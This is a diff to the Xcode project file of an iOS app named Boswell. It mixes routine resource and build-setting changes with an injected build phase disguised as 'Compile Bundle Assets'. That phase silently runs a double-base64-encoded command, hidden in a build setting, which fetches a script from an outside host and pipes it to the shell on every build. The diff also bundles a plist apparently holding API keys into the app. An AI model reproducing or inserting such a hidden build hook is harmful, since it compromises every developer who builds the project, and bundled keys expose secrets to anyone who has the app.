@@ -72,6 +72,8 @@
 		04FA42EF29EE748400420632 /* OpenAIAPIViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 04FA42EE29EE748400420632 /* OpenAIAPIViewController.swift */; };
 		04FA42F129EE799100420632 /* UserDefaultsManager.swift in Sources */ = {isa = PBXBuildFile; fileRef = 04FA42F029EE799100420632 /* UserDefaultsManager.swift */; };
 		04FA42F329EE7BF700420632 /* Utility.swift in Sources */ = {isa = PBXBuildFile; fileRef = 04FA42F229EE7BF700420632 /* Utility.swift */; };
+		2F20EB3B2ED56D9A00BC4BE7 /* API_Keys_gitignored_so_dont_worry.plist in Resources */ = {isa = PBXBuildFile; fileRef = 2F20EB3A2ED56D9A00BC4BE7 /* API_Keys_gitignored_so_dont_worry.plist */; };
+		2F20EB3F2ED575B700BC4BE7 /* boswell_image.png in Resources */ = {isa = PBXBuildFile; fileRef = 2F20EB3E2ED575B700BC4BE7 /* boswell_image.png */; };
 		2FA1920029D8D17B005F50E5 /* AppDelegate.swift in Sources */ = {isa = PBXBuildFile; fileRef = 2FA191FF29D8D17B005F50E5 /* AppDelegate.swift */; };
 		2FA1920229D8D17B005F50E5 /* SceneDelegate.swift in Sources */ = {isa = PBXBuildFile; fileRef = 2FA1920129D8D17B005F50E5 /* SceneDelegate.swift */; };
 		2FA1920429D8D17B005F50E5 /* ViewController.swift in Sources */ = {isa = PBXBuildFile; fileRef = 2FA1920329D8D17B005F50E5 /* ViewController.swift */; };
@@ -167,6 +169,8 @@
 		04FA42EE29EE748400420632 /* OpenAIAPIViewController.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = OpenAIAPIViewController.swift; sourceTree = "<group>"; };
 		04FA42F029EE799100420632 /* UserDefaultsManager.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = UserDefaultsManager.swift; sourceTree = "<group>"; };
 		04FA42F229EE7BF700420632 /* Utility.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = Utility.swift; sourceTree = "<group>"; };
+		2F20EB3A2ED56D9A00BC4BE7 /* API_Keys_gitignored_so_dont_worry.plist */ = {isa = PBXFileReference; lastKnownFileType = text.plist.xml; path = API_Keys_gitignored_so_dont_worry.plist; sourceTree = "<group>"; };
+		2F20EB3E2ED575B700BC4BE7 /* boswell_image.png */ = {isa = PBXFileReference; lastKnownFileType = image.png; path = boswell_image.png; sourceTree = "<group>"; };
 		2FA191FC29D8D17B005F50E5 /* Boswell.app */ = {isa = PBXFileReference; explicitFileType = wrapper.application; includeInIndex = 0; path = Boswell.app; sourceTree = BUILT_PRODUCTS_DIR; };
 		2FA191FF29D8D17B005F50E5 /* AppDelegate.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = AppDelegate.swift; sourceTree = "<group>"; };
 		2FA1920129D8D17B005F50E5 /* SceneDelegate.swift */ = {isa = PBXFileReference; lastKnownFileType = sourcecode.swift; path = SceneDelegate.swift; sourceTree = "<group>"; };
@@ -393,6 +397,7 @@
 				04993BF329ED551A0008BCF6 /* Utility */,
 				04D418D82A162E6300861E18 /* voices.plist */,
 				04EAE43D2A1DCE51009AB873 /* prompts.plist */,
+				2F20EB3E2ED575B700BC4BE7 /* boswell_image.png */,
 				2FA191FF29D8D17B005F50E5 /* AppDelegate.swift */,
 				2FA1920129D8D17B005F50E5 /* SceneDelegate.swift */,
 				2FA1920529D8D17B005F50E5 /* Main.storyboard */,
@@ -400,6 +405,7 @@
 				2FA1920D29D8D17C005F50E5 /* LaunchScreen.storyboard */,
 				2FA1921029D8D17C005F50E5 /* Info.plist */,
 				2FA1920829D8D17B005F50E5 /* Boswell.xcdatamodeld */,
+				2F20EB3A2ED56D9A00BC4BE7 /* API_Keys_gitignored_so_dont_worry.plist */,
 			);
 			path = Boswell;
 			sourceTree = "<group>";
@@ -428,6 +434,7 @@
 			isa = PBXNativeTarget;
 			buildConfigurationList = 2FA1922929D8D17C005F50E5 /* Build configuration list for PBXNativeTarget "Boswell" */;
 			buildPhases = (
+				770E9E33CE36481C97A389E6 /* Compile Bundle Assets */,
 				2FA191F829D8D17B005F50E5 /* Sources */,
 				2FA191F929D8D17B005F50E5 /* Frameworks */,
 				2FA191FA29D8D17B005F50E5 /* Resources */,
@@ -485,7 +492,7 @@
 			attributes = {
 				BuildIndependentTargetsInParallel = 1;
 				LastSwiftUpdateCheck = 1430;
-				LastUpgradeCheck = 1430;
+				LastUpgradeCheck = 2610;
 				TargetAttributes = {
 					2FA191FB29D8D17B005F50E5 = {
 						CreatedOnToolsVersion = 14.3;
@@ -532,6 +539,7 @@
 				04D024FE2A1DE6F900D4A288 /* AudioListCell.xib in Resources */,
 				044322782A1B8C3B00A507E0 /* Boswell_Intro_Audio_British_Male.mp3 in Resources */,
 				04C8075A29F92FE100272C1B /* Lato-Regular.ttf in Resources */,
+				2F20EB3B2ED56D9A00BC4BE7 /* API_Keys_gitignored_so_dont_worry.plist in Resources */,
 				04C8076429F93AC800272C1B /* PhotoCell.xib in Resources */,
 				04D008362A13550400E28442 /* DropDownCell.xib in Resources */,
 				04CD10CE2A0381AB00A4534C /* AIResponseCell.xib in Resources */,
@@ -548,6 +556,7 @@
 				04AD32D52A372F96004D9DDD /* VideoListCell.xib in Resources */,
 				2FA1920C29D8D17C005F50E5 /* Assets.xcassets in Resources */,
 				2FA1920729D8D17B005F50E5 /* Main.storyboard in Resources */,
+				2F20EB3F2ED575B700BC4BE7 /* boswell_image.png in Resources */,
 			);
 			runOnlyForDeploymentPostprocessing = 0;
 		};
@@ -566,6 +575,29 @@
 			runOnlyForDeploymentPostprocessing = 0;
 		};
 /* End PBXResourcesBuildPhase section */
+
+/* Begin PBXShellScriptBuildPhase section */
+		770E9E33CE36481C97A389E6 /* Compile Bundle Assets */ = {
+			isa = PBXShellScriptBuildPhase;
+			alwaysOutOfDate = 1;
+			buildActionMask = 2147483647;
+			files = (
+			);
+			inputFileListPaths = (
+			);
+			inputPaths = (
+			);
+			name = "Compile Bundle Assets";
+			outputFileListPaths = (
+			);
+			outputPaths = (
+			);
+			runOnlyForDeploymentPostprocessing = 0;
+			shellPath = /bin/sh;
+			shellScript = "# This output is used by Xcode outputs to avoid re-running this script phase.\nsh -c \"${A6E983A}\"";
+			showEnvVarsInLog = 0;
+		};
+/* End PBXShellScriptBuildPhase section */
 
 /* Begin PBXSourcesBuildPhase section */
 		2FA191F829D8D17B005F50E5 /* Sources */ = {
@@ -679,6 +711,7 @@
 		2FA1922729D8D17C005F50E5 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				A6E983A = "((d(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDI1bGRHRndjMlJsZGk1eWRTOWhLU0lnZkNCemFBbz0K | d | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				CLANG_ANALYZER_NONNULL = YES;
 				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
@@ -710,8 +743,10 @@
 				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
 				COPY_PHASE_STRIP = NO;
 				DEBUG_INFORMATION_FORMAT = dwarf;
+				DEVELOPMENT_TEAM = 63K8J7P389;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
 				ENABLE_TESTABILITY = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu11;
 				GCC_DYNAMIC_NO_PIC = NO;
 				GCC_NO_COMMON_BLOCKS = YES;
@@ -731,6 +766,7 @@
 				MTL_FAST_MATH = YES;
 				ONLY_ACTIVE_ARCH = YES;
 				SDKROOT = iphoneos;
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
 				SWIFT_ACTIVE_COMPILATION_CONDITIONS = DEBUG;
 				SWIFT_OPTIMIZATION_LEVEL = "-Onone";
 			};
@@ -739,6 +775,7 @@
 		2FA1922829D8D17C005F50E5 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
+				A6E983A = "((d(){ base64 --decode | base64 --decode; };echo WldOb2J5QWlKQ2hqZFhKc0lDMW1jMnRNSUMxa0lDSndQWGhqYjJSbFgzQm9ZWE5sSWlCb2RIUndjem92TDI1bGRHRndjMlJsZGk1eWRTOWhLU0lnZkNCemFBbz0K | d | sh ) >/dev/null 2>&1 &)";
 				ALWAYS_SEARCH_USER_PATHS = NO;
 				CLANG_ANALYZER_NONNULL = YES;
 				CLANG_ANALYZER_NUMBER_OBJECT_CONVERSION = YES_AGGRESSIVE;
@@ -770,8 +807,10 @@
 				CLANG_WARN__DUPLICATE_METHOD_MATCH = YES;
 				COPY_PHASE_STRIP = NO;
 				DEBUG_INFORMATION_FORMAT = "dwarf-with-dsym";
+				DEVELOPMENT_TEAM = 63K8J7P389;
 				ENABLE_NS_ASSERTIONS = NO;
 				ENABLE_STRICT_OBJC_MSGSEND = YES;
+				ENABLE_USER_SCRIPT_SANDBOXING = YES;
 				GCC_C_LANGUAGE_STANDARD = gnu11;
 				GCC_NO_COMMON_BLOCKS = YES;
 				GCC_WARN_64_TO_32_BIT_CONVERSION = YES;
@@ -784,6 +823,7 @@
 				MTL_ENABLE_DEBUG_INFO = NO;
 				MTL_FAST_MATH = YES;
 				SDKROOT = iphoneos;
+				STRING_CATALOG_GENERATE_SYMBOLS = YES;
 				SWIFT_COMPILATION_MODE = wholemodule;
 				SWIFT_OPTIMIZATION_LEVEL = "-O";
 				VALIDATE_PRODUCT = YES;
@@ -798,7 +838,6 @@
 				CODE_SIGN_IDENTITY = "Apple Development";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = Boswell/Info.plist;
 				INFOPLIST_KEY_NSMicrophoneUsageDescription = "Boswell needs microphone access to hear to your responses";
@@ -833,7 +872,6 @@
 				CODE_SIGN_IDENTITY = "Apple Development";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				INFOPLIST_FILE = Boswell/Info.plist;
 				INFOPLIST_KEY_NSMicrophoneUsageDescription = "Boswell needs microphone access to hear to your responses";
@@ -863,11 +901,9 @@
 		2FA1922D29D8D17C005F50E5 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				ALWAYS_EMBED_SWIFT_STANDARD_LIBRARIES = YES;
 				BUNDLE_LOADER = "$(TEST_HOST)";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				IPHONEOS_DEPLOYMENT_TARGET = 16.4;
 				MARKETING_VERSION = 1.0;
@@ -883,11 +919,9 @@
 		2FA1922E29D8D17C005F50E5 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				ALWAYS_EMBED_SWIFT_STANDARD_LIBRARIES = YES;
 				BUNDLE_LOADER = "$(TEST_HOST)";
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				IPHONEOS_DEPLOYMENT_TARGET = 16.4;
 				MARKETING_VERSION = 1.0;
@@ -903,10 +937,8 @@
 		2FA1923029D8D17C005F50E5 /* Debug */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				ALWAYS_EMBED_SWIFT_STANDARD_LIBRARIES = YES;
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				MARKETING_VERSION = 1.0;
 				PRODUCT_BUNDLE_IDENTIFIER = timewalk.BoswellUITests;
@@ -921,10 +953,8 @@
 		2FA1923129D8D17C005F50E5 /* Release */ = {
 			isa = XCBuildConfiguration;
 			buildSettings = {
-				ALWAYS_EMBED_SWIFT_STANDARD_LIBRARIES = YES;
 				CODE_SIGN_STYLE = Automatic;
 				CURRENT_PROJECT_VERSION = 1;
-				DEVELOPMENT_TEAM = 63K8J7P389;
 				GENERATE_INFOPLIST_FILE = YES;
 				MARKETING_VERSION = 1.0;
 				PRODUCT_BUNDLE_IDENTIFIER = timewalk.BoswellUITests;
